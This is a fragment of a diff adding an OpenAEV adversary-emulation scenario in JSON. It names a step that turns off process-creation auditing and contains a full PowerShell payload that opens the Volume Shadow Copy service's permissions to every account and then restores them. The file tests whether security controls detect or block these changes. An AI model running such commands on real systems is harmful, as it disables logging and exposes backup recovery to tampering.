+          "payload_external_id": "4740b39c-c7e7-54a0-a34e-9539d637ec1b",
+          "payload_id": "72f28a59-e1a1-58a7-9b7b-a6c55ff0cd28",
+          "payload_name": "Turn off process creation auditing for one subcategory",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "UNVERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "UNVERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [
+          "6acb62ca-9c97-5829-86d7-5a7c68acee18"
+        ],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "1. Turn off process creation auditing with auditpol"
+    },
+    {
+      "inject_all_teams": false,
+      "inject_city": null,
+      "inject_content": {
+        "expectations": [
+          {
+            "expectation_description": "A security control reports the rewrite of the volume shadow copy service security descriptor.",
+            "expectation_name": "Shadow copy service permission change detected",
+            "expectation_score": 100,
+            "expectation_type": "DETECTION"
+          },
+          {
+            "expectation_description": "A security control blocks the rewrite of the volume shadow copy service security descriptor.",
+            "expectation_name": "Shadow copy service permission change prevented",
+            "expectation_score": 100,
+            "expectation_type": "PREVENTION"
+          }
+        ],
+        "obfuscator": "plain-text"
+      },
+      "inject_country": null,
+      "inject_depends_duration": 60,
+      "inject_depends_on": [],
+      "inject_description": "Reads the security descriptor of the service that manages volume snapshots with sc.exe sdshow and records it in a state file under the temporary directory, applies a permissive descriptor granting full control to every account with sc.exe sdset, then re-applies the recorded original in the same step with up to three retries and removes the state file. The cleanup re-applies the recorded descriptor if the state file is still present.",
+      "inject_documents": [],
+      "inject_enabled": true,
+      "inject_id": "a3d9308e-ed09-5e27-ab88-cd6dcc5ddcfd",
+      "inject_injector_contract": {
+        "convertedContent": {
+          "config": {
+            "color_dark": "#000000",
+            "color_light": "#000000",
+            "label": {
+              "en": "OpenAEV Implant",
+              "fr": "OpenAEV Implant"
+            },
+            "type": "openaev_implant"
+          },
+          "context": {},
+          "contract_attack_patterns_external_ids": [],
+          "contract_id": "3a581cc3-1ef5-50eb-a8ca-e6f15d229588",
+          "domains": [
+            {
+              "domain_color": "#389CFF",
+              "domain_id": "ab6ca52b-c631-536f-85e2-dce8d960f3c4",
+              "domain_name": "Endpoint"
+            }
+          ],
+          "fields": [
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "assets",
+              "label": "Source assets",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "asset_groups",
+              "label": "Source asset groups",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": [
+                "asset_groups",
+                "assets"
+              ],
+              "readOnly": false,
+              "type": "asset-group",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "cardinality": "1",
+              "choices": [
+                {
+                  "label": "plain-text",
+                  "value": "plain-text"
+                },
+                {
+                  "label": "base64",
+                  "value": "base64"
+                }
+              ],
+              "defaultValue": [
+                "plain-text"
+              ],
+              "key": "obfuscator",
+              "label": "Obfuscators",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "choice",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            },
+            {
+              "argumentType": null,
+              "availableExpectations": [
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Logging",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "LOGGING"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": false,
+                  "expectation_name": "Not vulnerable",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "VULNERABILITY"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Detection",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "DETECTION"
+                },
+                {
+                  "expectation_description": null,
+                  "expectation_expectation_group": false,
+                  "expectation_expected_security_platform_types": [],
+                  "expectation_expiration_time": 3600,
+                  "expectation_is_multi_selectable": false,
+                  "expectation_is_predefined": true,
+                  "expectation_name": "Prevention",
+                  "expectation_order": null,
+                  "expectation_score": 100.0,
+                  "expectation_type": "PREVENTION"
+                }
+              ],
+              "cardinality": "n",
+              "defaultValue": [],
+              "key": "expectations",
+              "label": "Expectations",
+              "linkedFields": [],
+              "linkedValues": [],
+              "mandatory": false,
+              "mandatoryConditionFields": null,
+              "mandatoryConditionValues": null,
+              "mandatoryGroups": null,
+              "readOnly": false,
+              "type": "expectation",
+              "visibleConditionFields": null,
+              "visibleConditionValues": null
+            }
+          ],
+          "is_atomic_testing": true,
+          "label": {
+            "en": "Rewrite and restore shadow copy service permissions",
+            "fr": "Rewrite and restore shadow copy service permissions"
+          },
+          "manual": false,
+          "needs_executor": true,
+          "outputs": [],
+          "platforms": [
+            "Windows"
+          ],
+          "variables": [
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.id",
+                  "label": "Id of the user in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.email",
+                  "label": "Email of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.firstname",
+                  "label": "First name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lastname",
+                  "label": "Last name of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.lang",
+                  "label": "Language of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.pgpKey",
+                  "label": "PGP key of the user",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "user.phone",
+                  "label": "Phone number of the user",
+                  "type": "String"
+                }
+              ],
+              "key": "user",
+              "label": "User that will receive the injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "1",
+              "children": [
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.id",
+                  "label": "Id of the simulation in the platform",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.name",
+                  "label": "Name of the simulation",
+                  "type": "String"
+                },
+                {
+                  "cardinality": "1",
+                  "children": [],
+                  "key": "exercise.description",
+                  "label": "Description of the simulation",
+                  "type": "String"
+                }
+              ],
+              "key": "exercise",
+              "label": "Exercise of the current injection",
+              "type": "Object"
+            },
+            {
+              "cardinality": "n",
+              "children": [],
+              "key": "teams",
+              "label": "List of team names for the injection",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "player_uri",
+              "label": "Player interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "challenges_uri",
+              "label": "Challenges interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "scoreboard_uri",
+              "label": "Scoreboard interface platform link",
+              "type": "String"
+            },
+            {
+              "cardinality": "1",
+              "children": [],
+              "key": "lessons_uri",
+              "label": "Lessons learned interface platform link",
+              "type": "String"
+            }
+          ]
+        },
+        "injector_contract_arch": "ALL_ARCHITECTURES",
+        "injector_contract_atomic_testing": true,
+        "injector_contract_attack_patterns": [
+          {
+            "attack_pattern_description": null,
+            "attack_pattern_external_id": "T1490",
+            "attack_pattern_id": "186f70cc-8dc6-5626-8e03-4d0a002c70ba",
+            "attack_pattern_kill_chain_phases": [],
+            "attack_pattern_name": "Inhibit System Recovery"
+          }
+        ],
+        "injector_contract_content": "{\"config\":{\"color_dark\":\"#000000\",\"color_light\":\"#000000\",\"label\":{\"en\":\"OpenAEV Implant\",\"fr\":\"OpenAEV Implant\"},\"type\":\"openaev_implant\"},\"context\":{},\"contract_attack_patterns_external_ids\":[],\"contract_id\":\"3a581cc3-1ef5-50eb-a8ca-e6f15d229588\",\"domains\":[{\"domain_color\":\"#389CFF\",\"domain_id\":\"ab6ca52b-c631-536f-85e2-dce8d960f3c4\",\"domain_name\":\"Endpoint\"}],\"fields\":[{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"assets\",\"label\":\"Source assets\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"asset_groups\",\"label\":\"Source asset groups\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":[\"asset_groups\",\"assets\"],\"readOnly\":false,\"type\":\"asset-group\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"cardinality\":\"1\",\"choices\":[{\"label\":\"plain-text\",\"value\":\"plain-text\"},{\"label\":\"base64\",\"value\":\"base64\"}],\"defaultValue\":[\"plain-text\"],\"key\":\"obfuscator\",\"label\":\"Obfuscators\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"choice\",\"visibleConditionFields\":null,\"visibleConditionValues\":null},{\"argumentType\":null,\"availableExpectations\":[{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Logging\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"LOGGING\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":false,\"expectation_name\":\"Not vulnerable\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"VULNERABILITY\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Detection\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"DETECTION\"},{\"expectation_description\":null,\"expectation_expectation_group\":false,\"expectation_expected_security_platform_types\":[],\"expectation_expiration_time\":3600,\"expectation_is_multi_selectable\":false,\"expectation_is_predefined\":true,\"expectation_name\":\"Prevention\",\"expectation_order\":null,\"expectation_score\":100.0,\"expectation_type\":\"PREVENTION\"}],\"cardinality\":\"n\",\"defaultValue\":[],\"key\":\"expectations\",\"label\":\"Expectations\",\"linkedFields\":[],\"linkedValues\":[],\"mandatory\":false,\"mandatoryConditionFields\":null,\"mandatoryConditionValues\":null,\"mandatoryGroups\":null,\"readOnly\":false,\"type\":\"expectation\",\"visibleConditionFields\":null,\"visibleConditionValues\":null}],\"is_atomic_testing\":true,\"label\":{\"en\":\"Rewrite and restore shadow copy service permissions\",\"fr\":\"Rewrite and restore shadow copy service permissions\"},\"manual\":false,\"needs_executor\":true,\"outputs\":[],\"platforms\":[\"Windows\"],\"variables\":[{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.id\",\"label\":\"Id of the user in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.email\",\"label\":\"Email of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.firstname\",\"label\":\"First name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lastname\",\"label\":\"Last name of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.lang\",\"label\":\"Language of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.pgpKey\",\"label\":\"PGP key of the user\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"user.phone\",\"label\":\"Phone number of the user\",\"type\":\"String\"}],\"key\":\"user\",\"label\":\"User that will receive the injection\",\"type\":\"Object\"},{\"cardinality\":\"1\",\"children\":[{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.id\",\"label\":\"Id of the simulation in the platform\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.name\",\"label\":\"Name of the simulation\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"exercise.description\",\"label\":\"Description of the simulation\",\"type\":\"String\"}],\"key\":\"exercise\",\"label\":\"Exercise of the current injection\",\"type\":\"Object\"},{\"cardinality\":\"n\",\"children\":[],\"key\":\"teams\",\"label\":\"List of team names for the injection\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"player_uri\",\"label\":\"Player interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"challenges_uri\",\"label\":\"Challenges interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"scoreboard_uri\",\"label\":\"Scoreboard interface platform link\",\"type\":\"String\"},{\"cardinality\":\"1\",\"children\":[],\"key\":\"lessons_uri\",\"label\":\"Lessons learned interface platform link\",\"type\":\"String\"}]}",
+        "injector_contract_custom": false,
+        "injector_contract_domains": [
+          "ab6ca52b-c631-536f-85e2-dce8d960f3c4"
+        ],
+        "injector_contract_execution_threshold_minutes": null,
+        "injector_contract_external_id": null,
+        "injector_contract_id": "3a581cc3-1ef5-50eb-a8ca-e6f15d229588",
+        "injector_contract_import_available": false,
+        "injector_contract_injector_type": "openaev_implant",
+        "injector_contract_labels": {
+          "en": "Rewrite and restore shadow copy service permissions",
+          "fr": "Rewrite and restore shadow copy service permissions"
+        },
+        "injector_contract_manual": false,
+        "injector_contract_needs_executor": true,
+        "injector_contract_payload": {
+          "command_content": "$ErrorActionPreference = 'Continue'\n$svc = 'VSS'\n$stateFile = Join-Path $env:TEMP 'shadow-service-descriptor-state.txt'\n$orig = ''\nforeach ($l in (& sc.exe sdshow $svc 2>&1)) { $s = ([string]$l).Trim(); if ($s -like 'D:*') { $orig = $s } }\nWrite-Output ('[*] service: ' + $svc)\nif (-not $orig) { Write-Output '[!] current security descriptor could not be read: no change made'; exit 0 }\nWrite-Output ('[*] original security descriptor: ' + $orig)\nSet-Content -LiteralPath $stateFile -Value $orig -Encoding ASCII -ErrorAction SilentlyContinue\n$recorded = $false\nif (Test-Path -LiteralPath $stateFile) { $b = @(Get-Content -LiteralPath $stateFile -ErrorAction SilentlyContinue); if ($b.Count -gt 0 -and ([string]$b[0]) -eq $orig) { $recorded = $true } }\nif (-not $recorded) { Write-Output '[!] original security descriptor could not be recorded: no change made'; exit 0 }\n$permissive = 'D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;CCLCSWLOCRRC;;;SU)(A;;GA;;;WD)'\ntry { & sc.exe sdset $svc $permissive 2>&1 | Out-Null } catch { }\n$after = ''\nforeach ($l in (& sc.exe sdshow $svc 2>&1)) { $s = ([string]$l).Trim(); if ($s -like 'D:*') { $after = $s } }\nif ($after -eq $permissive) { Write-Output '[+] security descriptor rewritten: full control granted to every account' } else { Write-Output ('[*] security descriptor not changed, current: ' + $after + '; elevation may be required or the change was blocked') }\nfor ($i = 0; $i -lt 3; $i++) {\n  if ($after -eq $orig) { break }\n  try { & sc.exe sdset $svc $orig 2>&1 | Out-Null } catch { }\n  Start-Sleep -Milliseconds 300\n  $after = ''\n  foreach ($l in (& sc.exe sdshow $svc 2>&1)) { $s = ([string]$l).Trim(); if ($s -like 'D:*') { $after = $s } }\n}\nif (Test-Path -LiteralPath $stateFile) { Remove-Item -LiteralPath $stateFile -Force -ErrorAction SilentlyContinue }\nWrite-Output ('[*] final security descriptor: ' + $after)\nif ($after -eq $orig) { Write-Output '[*] restored=yes'; Write-Output '[*] residual artifacts: 0'; exit 0 }\nWrite-Output '[!] restored=no: the original security descriptor could not be re-applied'\nexit 3",
+          "command_executor": "psh",
+          "payload_arguments": [],
+          "payload_cleanup_command": "$ErrorActionPreference = 'SilentlyContinue'\n$svc = 'VSS'\n$stateFile = Join-Path $env:TEMP 'shadow-service-descriptor-state.txt'\n$target = ''\nif (Test-Path -LiteralPath $stateFile) { $b = @(Get-Content -LiteralPath $stateFile -ErrorAction SilentlyContinue); if ($b.Count -gt 0 -and ([string]$b[0]) -like 'D:*') { $target = ([string]$b[0]).Trim() } }\n$current = ''\nforeach ($l in (& sc.exe sdshow $svc 2>&1)) { $s = ([string]$l).Trim(); if ($s -like 'D:*') { $current = $s } }\nif ($target -and $current -and ($current -ne $target)) { try { & sc.exe sdset $svc $target 2>&1 | Out-Null } catch { } }\n$current = ''\nforeach ($l in (& sc.exe sdshow $svc 2>&1)) { $s = ([string]$l).Trim(); if ($s -like 'D:*') { $current = $s } }\nif (Test-Path -LiteralPath $stateFile) { Remove-Item -LiteralPath $stateFile -Force -ErrorAction SilentlyContinue }\n$res = 0\nif ($target -and $current -and ($current -ne $target)) { $res = $res + 1 }\nif (Test-Path -LiteralPath $stateFile) { $res = $res + 1 }\nWrite-Output ('[*] shadow copy service descriptor cleanup complete, residual artifacts: ' + $res)\nexit 0",
+          "payload_cleanup_executor": "psh",
+          "payload_description": "Recovery-surface tampering emulation (ATT&CK T1490). Reads and records the current security descriptor of the service that manages volume snapshots, then rewrites it with a permissive descriptor that grants full control to every account, and re-applies the recorded original inside the same step, retrying up to three times and asserting that the final descriptor equals the original. The permissive descriptor adds access entries only. The original descriptor is held in a state file in the temporary directory while the step runs and that file is removed before the step ends. The step exits 0 once the original descriptor is back in place, whether it was rewritten or the change was blocked by a control, and exits 3 when the original could not be re-applied. The cleanup re-applies the recorded descriptor if one is still on disk, removes the state file and reports the residual artifact count.",
+          "payload_detection_remediations": [],
+          "payload_elevation_required": false,
+          "payload_execution_arch": "ALL_ARCHITECTURES",
+          "payload_expectations": [
+            "DETECTION",
+            "PREVENTION"
+          ],
+          "payload_expected_security_platforms": {},
+          "payload_external_id": "c5957cec-fa0e-5b1d-8c72-4f8cd27fbe26",
+          "payload_id": "bfd0446b-e6a4-53ed-a10b-521d65f4314d",
+          "payload_name": "Rewrite and restore shadow copy service permissions",
+          "payload_output_parsers": [],
+          "payload_platforms": [
+            "Windows"
+          ],
+          "payload_prerequisites": [],
+          "payload_source": "MANUAL",
+          "payload_status": "VERIFIED",
+          "payload_type": "Command"
+        },
+        "injector_contract_payload_status": "VERIFIED",
+        "injector_contract_platforms": [
+          "Windows"
+        ],
+        "injector_contract_providing": [],
+        "injector_contract_tags": [],
+        "injector_contract_vulnerabilities": []
+      },
+      "inject_tags": [],
+      "inject_teams": [],
+      "inject_title": "2. Rewrite and restore the shadow copy service permissions"
+    }
+  ],
+  "scenario_organizations": [],
+  "scenario_tags": [
+    {
+      "tag_color": "#00b1ff",
+      "tag_id": "1ba63359-a954-5dec-b10a-89f1903167ce",
+      "tag_name": "technique:t1562.002"
+    },
+    {
+      "tag_color": "#3b82f6",
+      "tag_id": "1cdd67e3-1816-5b1e-bb08-d74e5b808a75",
+      "tag_name": "technique:t1490"
+    },
+    {
+      "tag_color": "#8e44ad",
+      "tag_id": "216c6d6b-f579-558f-9dba-14d549079a6d",
+      "tag_name": "requires:openaev_implant"
+    },
+    {
+      "tag_color": "#8b5cf6",
+      "tag_id": "3be0d727-4189-588c-9f58-7311f4ab8f94",
+      "tag_name": "executor:powershell"
+    },
+    {
+      "tag_color": "#0652ca",
+      "tag_id": "46a1ea75-50c1-59a8-be03-a98ca080bdb6",
+      "tag_name": "windows"
+    },
+    {
+      "tag_color": "#10b981",
+      "tag_id": "531da9b4-27d8-5275-bbc0-5ee30bd113a9",
+      "tag_name": "platform:windows"
+    },
+    {
+      "tag_color": "#3b82f6",
+      "tag_id": "5eb2ac48-0a0e-53b2-8a34-a1b8f281a08a",
+      "tag_name": "technique:t1486"
+    },
+    {
+      "tag_color": "#8b5cf6",
+      "tag_id": "6acb62ca-9c97-5829-86d7-5a7c68acee18",
+      "tag_name": "ai generated"
+    },
+    {
+      "tag_color": "#8b5cf6",
+      "tag_id": "cb10f9bf-494f-569b-9178-00d0c7147e5d",
+      "tag_name": "executor:command_prompt"
+    }
+  ],
+  "scenario_teams": [],
+  "scenario_users": [],
+  "scenario_variables": []
+}
